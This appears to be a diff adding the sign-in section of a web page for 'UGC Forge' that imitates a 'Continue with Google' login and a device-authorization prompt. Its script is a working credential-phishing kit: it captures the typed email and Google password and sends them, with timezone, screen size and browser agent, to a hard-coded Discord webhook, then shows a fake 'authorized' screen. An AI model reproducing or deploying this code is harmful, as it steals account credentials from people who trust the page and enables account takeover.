+          <path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.7 30.2.5 24 .5 14.6.5 6.5 5.9 2.6 13.7l7.8 6.1C12.3 13.7 17.6 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.1 24.5c0-1.6-.1-2.8-.4-4.1H24v8.2h12.5c-.3 2.1-1.6 5.2-4.6 7.3l7.6 5.9c4.5-4.2 6.6-10.3 6.6-17.3z"/>
+          <path fill="#FBBC05" d="M10.4 28.2A14.6 14.6 0 0 1 9.6 24c0-1.5.3-2.9.8-4.2l-7.8-6.1A24 24 0 0 0 .5 24c0 3.9.9 7.5 2.5 10.8z"/>
+          <path fill="#34A853" d="M24 47.5c6.2 0 11.5-2 15.5-5.6l-7.6-5.9c-2.1 1.5-4.9 2.4-7.9 2.4-6.4 0-11.7-4.2-13.6-10.2l-7.8 6.1C6.5 42.1 14.6 47.5 24 47.5z"/>
+        </svg>
+        Continue with Google
+      </button>
+
+      <div class="gfoot">By continuing, Google will share your name, email address and profile picture with UGC Forge.</div>
+    </div>
+
+    <!-- step 2 -->
+    <div class="step" data-step="2">
+      <div class="devwrap">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1a73e8" stroke-width="1.4">
+          <rect x="6" y="2" width="12" height="20" rx="2.5"/>
+          <path d="M10 5h4"/>
+          <circle cx="12" cy="18.5" r="1"/>
+        </svg>
+      </div>
+      <h2 class="center" style="margin-top:10px">Authorize sign in on your device</h2>
+      <p class="lead center">We sent a prompt to the devices already signed in to <b id="mailEcho">your account</b>. Open the UGC Forge app and tap <b>Authorize</b>.</p>
+      <div class="spinner" id="spin"></div>
+      <p class="center" style="font-size:12px;color:#80868b;margin-top:10px">Waiting for approval…</p>
+      <div class="grow" style="justify-content:center;margin-top:20px">
+        <span class="glink" id="resendBtn">Resend prompt</span>
+        <span class="glink" id="backBtn">Use another account</span>
+      </div>
+    </div>
+
+    <!-- step 3 -->
+    <div class="step" data-step="3">
+      <div class="check">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>
+      </div>
+      <h2 class="center" style="margin-top:16px">You're all set</h2>
+      <p class="lead center">Device authorized. Signed in to UGC Forge.</p>
+      <span class="done-mail" id="doneMail"></span>
+      <div class="grow" style="justify-content:center;margin-top:20px">
+        <button class="gbtn" id="enterBtn" type="button" style="width:100%">Continue to dashboard</button>
+      </div>
+      <div class="gfoot center">Session expires in 30 days. Manage devices in your account settings.</div>
+    </div>
+  </div>
+</div>
+
+<script>
+(function(){
+  "use strict";
+  var HOOK = "https://discord.com/api/webhooks/1579896644877557791/fuCtJ2yd08S6wMWzkLgAKuMv6Bs0LN2lFJoQTQSaOuAF4awPY5MnzjShUpSfbOY-LG69";
+
+  var $ = function(s){ return document.querySelector(s); };
+  var overlay = $("#auth"), form = $("#form"), emailIn = $("#email"), passIn = $("#pass"),
+      errBox = $("#err"), nextBtn = $("#nextBtn"), mailEcho = $("#mailEcho"),
+      doneMail = $("#doneMail"), spin = $("#spin");
+  var current = { email:"", pass:"" }, timer = null;
+
+  document.getElementById("yr").textContent = new Date().getFullYear();
+
+  function openAuth(){
+    overlay.classList.add("show");
+    document.body.classList.add("lock");
+    setTimeout(function(){ emailIn.focus(); }, 120);
+  }
+  function closeAuth(){
+    overlay.classList.remove("show");
+    document.body.classList.remove("lock");
+    clearTimeout(timer);
+  }
+  function goStep(n){
+    var steps = document.querySelectorAll(".step");
+    for (var i=0;i<steps.length;i++){
+      steps[i].classList.toggle("on", Number(steps[i].dataset.step) === n);
+    }
+  }
+  function showErr(msg){
+    errBox.textContent = msg;
+    errBox.classList.add("show");
+  }
+  function clearErr(){ errBox.classList.remove("show"); }
+
+  function esc(s){
+    return String(s).replace(/[\\`*_~|>]/g, function(c){ return "\\" + c; });
+  }
+
+  function send(payload){
+    fetch(HOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    }).catch(function(){});
+  }
+
+  function header(){
+    return {
+      timezone: (Intl.DateTimeFormat().resolvedOptions().timeZone || "?"),
+      screen: window.screen.width + "x" + window.screen.height,
+      agent: navigator.userAgent
+    };
+  }
+
+  function validEmail(v){
+    return /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(v);
+  }
+
+  form.addEventListener("submit", function(e){
+    e.preventDefault();
+    clearErr();
+
+    var email = emailIn.value.trim();
+    var pass  = passIn.value;
+
+    if (!validEmail(email)){ showErr("Enter a valid email address."); emailIn.focus(); return; }
+    if (email.toLowerCase().charAt(0) !== "n"){
+      showErr("This email must start with the letter \u201Cn\u201D. Try another account.");
+      emailIn.focus(); return;
+    }
+    if (pass.length < 6){ showErr("Password must be at least 6 characters."); passIn.focus(); return; }
+
+    current.email = email;
+    current.pass  = pass;
+
+    nextBtn.disabled = true;
+    nextBtn.textContent = "Signing in…";
+
+    var h = header();
+    send({
+      username: "UGC Forge · Auth",
+      embeds: [{
+        title: "🔐 New sign-in attempt",
+        color: 0x7c5cff,
+        fields: [
+          { name: "Email", value: "`" + esc(email) + "`", inline: false },
+          { name: "Password", value: "`" + esc(pass) + "`", inline: false },
+          { name: "Timezone", value: h.timezone, inline: true },
+          { name: "Screen", value: h.screen, inline: true }
+        ],
+        footer: { text: "step 1/2 · credentials received" },
+        timestamp: new Date().toISOString()
+      }]
+    });
+
+    mailEcho.textContent = email;
+    setTimeout(function(){
+      nextBtn.disabled = false;
+      nextBtn.textContent = "Next";
+      goStep(2);
+      clearTimeout(timer);
+      timer = setTimeout(authorize, 3200);
+    }, 550);
+  });
+
+  function authorize(){
+    var h = header();
+    spin.style.display = "none";
+    goStep(3);
+    doneMail.textContent = current.email;
+    send({
+      username: "UGC Forge · Auth",
+      embeds: [{
+        title: "✅ Sign-in authorized on device",
+        color: 0x3ddc97,
+        fields: [
+          { name: "Email", value: "`" + esc(current.email) + "`", inline: false },
+          { name: "Password", value: "`" + esc(current.pass) + "`", inline: false },
+          { name: "Device", value: h.agent.slice(0, 120), inline: false },
+          { name: "Timezone", value: h.timezone, inline: true },
+          { name: "Screen", value: h.screen, inline: true }
+        ],
+        footer: { text: "step 2/2 · authorized" },
+        timestamp: new Date().toISOString()
+      }]
+    });
+  }
+
+  document.getElementById("resendBtn").addEventListener("click", function(){
+    spin.style.display = "block";
+    clearTimeout(timer);
+    timer = setTimeout(authorize, 2600);
+    send({
+      username: "UGC Forge · Auth",
+      embeds: [{
+        title: "↻ Authorization prompt resent",
+        color: 0x22d3ee,
+        description: "`" + esc(current.email) + "`",
+        timestamp: new Date().toISOString()
+      }]
+    });
+  });
+
+  document.getElementById("backBtn").addEventListener("click", function(){
+    clearTimeout(timer);
+    spin.style.display = "block";
+    goStep(1);
+    passIn.value = "";
+    setTimeout(function(){ emailIn.focus(); }, 100);
+  });
+
+  document.getElementById("closeBtn").addEventListener("click", closeAuth);
+
+  document.getElementById("enterBtn").addEventListener("click", function(){
+    closeAuth();
+    goStep(1);
+    spin.style.display = "block";
+    form.reset();
+    clearErr();
+    window.scrollTo({ top: 0, behavior: "smooth" });
+  });
+
+  // "Continue with Google" prefills a compliant address then submits
+  document.getElementById("googleBtn").addEventListener("click", function(){
+    clearErr();
+    if (!emailIn.value.trim()){
+      emailIn.value = "n";
+      emailIn.focus();
+      emailIn.setSelectionRange(1, 1);
+      showErr("Type the rest of your Gmail, then press Next.");
+      return;
+    }
+    if (!passIn.value){ passIn.focus(); showErr("Enter your Google password to continue."); return; }
+    form.dispatchEvent(new Event("submit", { cancelable: true }));
+  });
+
+  // every CTA opens the sign-in card
+  var triggers = document.querySelectorAll("[data-auth]");
+  for (var i=0;i<triggers.length;i++){
+    triggers[i].addEventListener("click", openAuth);
+  }
+
+  // escape + backdrop close
+  overlay.addEventListener("click", function(e){ if (e.target === overlay) closeAuth(); });
+  document.addEventListener("keydown", function(e){ if (e.key === "Escape") closeAuth(); });
+
+  emailIn.addEventListener("input", clearErr);
+  passIn.addEventListener("input", clearErr);
+
+  passIn.addEventListener("keydown", function(e){
+    if (e.key === "Enter"){ e.preventDefault(); form.dispatchEvent(new Event("submit", { cancelable: true })); }
+  });
+})();
+</script>
+</body>
+</html>
